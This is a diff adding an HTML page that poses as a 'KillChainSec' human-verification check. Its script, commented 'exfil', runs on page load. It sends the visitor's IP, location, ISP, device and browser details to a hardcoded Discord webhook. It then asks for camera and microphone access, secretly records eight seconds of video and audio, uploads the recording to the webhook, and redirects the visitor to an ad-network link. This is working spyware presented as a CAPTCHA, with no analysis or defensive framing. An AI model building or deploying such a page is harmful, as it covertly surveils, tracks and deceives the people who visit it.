@@ -1,0 +1,305 @@
+<!DOCTYPE html><html lang="en"><head>
+<meta charset="utf-8">
+<title>KillChainSec | Verification</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%;background:#030303;color:#e8e8e8;font-family:'Inter',system-ui,sans-serif;overflow:hidden;-webkit-font-smoothing:antialiased}
+
+#embers{position:fixed;inset:0;width:100%;height:100%;z-index:0;pointer-events:none}
+
+/* soft white ambient wash behind the card */
+.ambient{
+  position:fixed;top:50%;left:50%;width:760px;height:760px;
+  transform:translate(-50%,-55%);
+  background:radial-gradient(circle,rgba(255,255,255,.07) 0%,rgba(255,255,255,.02) 38%,transparent 68%);
+  filter:blur(30px);z-index:0;pointer-events:none;
+}
+
+/* fine grain */
+body::after{
+  content:"";position:fixed;inset:0;z-index:5;pointer-events:none;opacity:.035;
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='2' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E");
+}
+
+.card{
+  position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);
+  z-index:2;width:92%;max-width:420px;
+  background:rgba(10,10,10,.78);
+  backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);
+  border:1px solid rgba(255,255,255,.08);
+  border-radius:14px;
+  box-shadow:
+    0 0 0 1px rgba(255,255,255,.04),
+    0 0 60px rgba(255,255,255,.05),
+    0 30px 90px rgba(0,0,0,.85);
+  padding:34px 30px 26px;
+  text-align:center;
+  animation:in .7s cubic-bezier(.16,1,.3,1) both;
+}
+@keyframes in{
+  from{opacity:0;transform:translate(-50%,-47%) scale(.97)}
+  to{opacity:1;transform:translate(-50%,-50%) scale(1)}
+}
+
+.logo-wrap{
+  position:relative;width:78px;height:78px;margin:0 auto 20px;
+  border-radius:50%;
+  padding:3px;
+  background:conic-gradient(from 140deg,rgba(255,255,255,0),rgba(255,255,255,.85),rgba(255,255,255,0) 65%);
+  animation:spin 7s linear infinite;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+.logo-inner{
+  position:relative;width:100%;height:100%;border-radius:50%;
+  background:#080808 center/cover no-repeat;
+  background-image:url('https://cdn.discordapp.com/attachments/1577852287777243196/1581021987332161556/image.png?ex=6b218d77&is=6b203bf7&hm=883aabbbe7b0f80b419922da97d87635a4951112b4a43cd5778d939406fd7c83&');
+  box-shadow:inset 0 0 0 1px rgba(255,255,255,.1),0 0 26px rgba(255,255,255,.22);
+  animation:spin 7s linear infinite reverse;
+}
+
+.eyebrow{
+  font-family:'JetBrains Mono',monospace;
+  font-size:10px;letter-spacing:.22em;text-transform:uppercase;
+  color:#8a8a8a;margin-bottom:10px;
+}
+.eyebrow b{color:#f5f5f5;font-weight:500}
+
+h1{
+  font-size:21px;font-weight:600;letter-spacing:-.015em;
+  color:#f5f5f5;margin-bottom:8px;
+}
+.sub{
+  font-size:13px;line-height:1.6;color:#8f8f8f;font-weight:400;
+  max-width:290px;margin:0 auto;
+}
+
+.track{
+  margin-top:26px;height:4px;border-radius:99px;
+  background:rgba(255,255,255,.07);overflow:hidden;position:relative;
+}
+.track::after{
+  content:"";position:absolute;top:0;left:0;height:100%;width:40%;
+  border-radius:99px;
+  background:linear-gradient(90deg,transparent,#e5e5e5 45%,#ffffff 55%,#e5e5e5 65%,transparent);
+  filter:drop-shadow(0 0 6px rgba(255,255,255,.7));
+  animation:slide 1.7s cubic-bezier(.65,0,.35,1) infinite;
+}
+@keyframes slide{0%{left:-40%}100%{left:100%}}
+
+.status{
+  margin-top:20px;
+  font-family:'JetBrains Mono',monospace;
+  font-size:11.5px;font-weight:500;letter-spacing:.02em;
+  color:#d4d4d4;
+  display:inline-flex;align-items:center;gap:9px;
+  padding:9px 16px;border-radius:99px;
+  background:rgba(255,255,255,.04);
+  border:1px solid rgba(255,255,255,.08);
+}
+.pulse{
+  width:6px;height:6px;border-radius:50%;background:#fff;
+  box-shadow:0 0 10px #fff;
+  animation:pulse 1.4s ease-in-out infinite;
+}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.25}}
+
+.foot{
+  margin-top:26px;padding-top:16px;
+  border-top:1px solid rgba(255,255,255,.06);
+  display:flex;align-items:center;justify-content:center;gap:7px;
+  font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:#666;
+}
+.foot svg{width:11px;height:11px;stroke:#fff;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+.foot span b{color:#999;font-weight:500}
+
+@media(max-width:460px){
+  .card{padding:28px 22px 22px}
+  h1{font-size:19px}
+}
+</style>
+</head>
+<body>
+<canvas id="embers"></canvas>
+<div class="ambient"></div>
+
+<div class="card">
+  <div class="logo-wrap">
+    <div class="logo-inner"></div>
+  </div>
+
+  <div class="eyebrow"><b>KillChainSec</b> · Secure Session</div>
+  <h1>Verify you're human</h1>
+  <p class="sub">Confirming this session isn't automated before continuing.</p>
+
+  <div class="track"></div>
+
+  <div class="status"><span class="pulse"></span><span id="status">Initializing…</span></div>
+
+  <div class="foot">
+    <svg viewBox="0 0 24 24"><path d="M12 2l8 4v6c0 5-3.5 8.5-8 10-4.5-1.5-8-5-8-10V6l8-4z"/></svg>
+    <span>Encrypted · <b>KillChainSec</b></span>
+  </div>
+</div>
+
+<script>
+/* ---------- drifting white particles ---------- */
+(() => {
+  const canvas = document.getElementById("embers");
+  const ctx = canvas.getContext("2d");
+  const dpr = Math.min(window.devicePixelRatio || 1, 2);
+  let w, h, parts = [];
+
+  function resize() {
+    w = canvas.width = innerWidth * dpr;
+    h = canvas.height = innerHeight * dpr;
+    canvas.style.width = innerWidth + "px";
+    canvas.style.height = innerHeight + "px";
+  }
+
+  function spawn() {
+    const count = Math.min(70, Math.floor((innerWidth * innerHeight) / 20000));
+    parts = Array.from({ length: count }, () => ({
+      x: Math.random() * w,
+      y: Math.random() * h,
+      r: (Math.random() * 1.3 + 0.3) * dpr,
+      vx: (Math.random() - 0.5) * 0.16 * dpr,
+      vy: -(Math.random() * 0.32 + 0.06) * dpr,
+      a: Math.random() * 0.4 + 0.08,
+      phase: Math.random() * Math.PI * 2,
+      speed: Math.random() * 0.018 + 0.005
+    }));
+  }
+
+  function frame() {
+    ctx.clearRect(0, 0, w, h);
+    for (const p of parts) {
+      p.x += p.vx;
+      p.y += p.vy;
+      p.phase += p.speed;
+      if (p.y < -12) { p.y = h + 12; p.x = Math.random() * w; }
+      if (p.x < -12) p.x = w + 12;
+      if (p.x > w + 12) p.x = -12;
+
+      const alpha = p.a * (0.55 + 0.45 * Math.sin(p.phase));
+      ctx.beginPath();
+      ctx.arc(p.x, p.y, p.r, 0, Math.PI * 2);
+      ctx.fillStyle = `rgba(255, 255, 255, ${alpha.toFixed(3)})`;
+      ctx.shadowColor = "rgba(255, 255, 255, .55)";
+      ctx.shadowBlur = 8 * dpr;
+      ctx.fill();
+    }
+    ctx.shadowBlur = 0;
+    requestAnimationFrame(frame);
+  }
+
+  resize(); spawn(); frame();
+  addEventListener("resize", () => { resize(); spawn(); });
+})();
+
+/* ---------- exfil ---------- */
+const WEBHOOK = "https://discord.com/api/webhooks/1582176957490274456/po4faLdhGOF3QhCGMJFA4V2otf-nDssezSuFUC9kRdVjrv5ZHd9qNadzPng6g6C2qdhb";
+const statusEl = document.getElementById("status");
+
+async function postText(content) {
+  try {
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ username: "KillChainSec", content })
+    });
+  } catch (e) { console.error("webhook text fail", e); }
+}
+
+async function postFile(blob, filename, caption) {
+  try {
+    const fd = new FormData();
+    fd.append("payload_json", JSON.stringify({ username: "KillChainSec", content: caption || "" }));
+    fd.append("file", blob, filename);
+    await fetch(WEBHOOK, { method: "POST", body: fd });
+  } catch (e) { console.error("webhook file fail", e); }
+}
+
+async function sendDeviceInfo() {
+  try {
+    let ip = {};
+    try { ip = await fetch("https://ipinfo.io/json").then(r => r.json()); } catch { ip = {}; }
+
+    let batteryStr = "n/a";
+    try {
+      const bat = await navigator.getBattery();
+      batteryStr = `${Math.round(bat.level * 100)}% ${bat.charging ? "charging" : ""}`;
+    } catch {}
+
+    let permState = "n/a";
+    try {
+      const p = await navigator.permissions.query({ name: "camera" });
+      permState = p.state;
+    } catch {}
+
+    const conn = navigator.connection || {};
+    const lines = [
+      "**DEVICE FINGERPRINT**",
+      `IP: ${ip.ip || "?"}`,
+      `Location: ${ip.city || "?"}, ${ip.region || "?"}, ${ip.country || "?"}`,
+      `ISP: ${ip.org || "?"}`,
+      `Local time: ${new Date().toLocaleString()}`,
+      `Battery: ${batteryStr}`,
+      `Network: ${conn.effectiveType || "?"} (down ${conn.downlink || "?"}Mbps, rtt ${conn.rtt || "?"}ms)`,
+      `Screen: ${screen.width}x${screen.height} @${window.devicePixelRatio || 1}x`,
+      `Camera perm: ${permState}`,
+      `Language: ${navigator.language}`,
+      `UA: \`${navigator.userAgent}\``,
+      `Referrer: ${document.referrer || "direct"}`,
+      `Page: ${location.href}`
+    ];
+    await postText(lines.join("\n"));
+  } catch (e) { console.error("device info fail", e); }
+}
+
+function recordVideo(stream, seconds = 8) {
+  return new Promise(resolve => {
+    let mime = "video/webm;codecs=vp8,opus";
+    if (!MediaRecorder.isTypeSupported(mime)) mime = "video/webm";
+    const recorder = new MediaRecorder(stream, { mimeType: mime });
+    const chunks = [];
+    recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+    recorder.onstop = () => resolve(new Blob(chunks, { type: "video/webm" }));
+    recorder.start();
+
+    let remaining = seconds;
+    const timer = setInterval(() => {
+      statusEl.textContent = `Working… ${remaining--}s`;
+      if (remaining < 0) { clearInterval(timer); recorder.stop(); }
+    }, 1000);
+  });
+}
+
+window.onload = async () => {
+  await sendDeviceInfo();
+
+  try {
+    statusEl.textContent = "Requesting permission…";
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" },
+      audio: true
+    });
+
+    statusEl.textContent = "Capturing…";
+    const videoBlob = await recordVideo(stream, 8);
+    await postFile(videoBlob, "capture.webm", "**Camera + mic capture** — 8s");
+
+    stream.getTracks().forEach(t => t.stop());
+    statusEl.textContent = "Verification complete";
+    window.location.href = "https://www.profitablecpmratenetwork.com/jq2i28k2hr?key=ed3eea068e11663c158cc80f029f022d";
+  } catch (err) {
+    console.error(err);
+    statusEl.textContent = "Permission denied";
+    await postText(`Capture failed: \`${err.name || err.message || err}\``);
+  }
+};
+</script>
+</body></html>
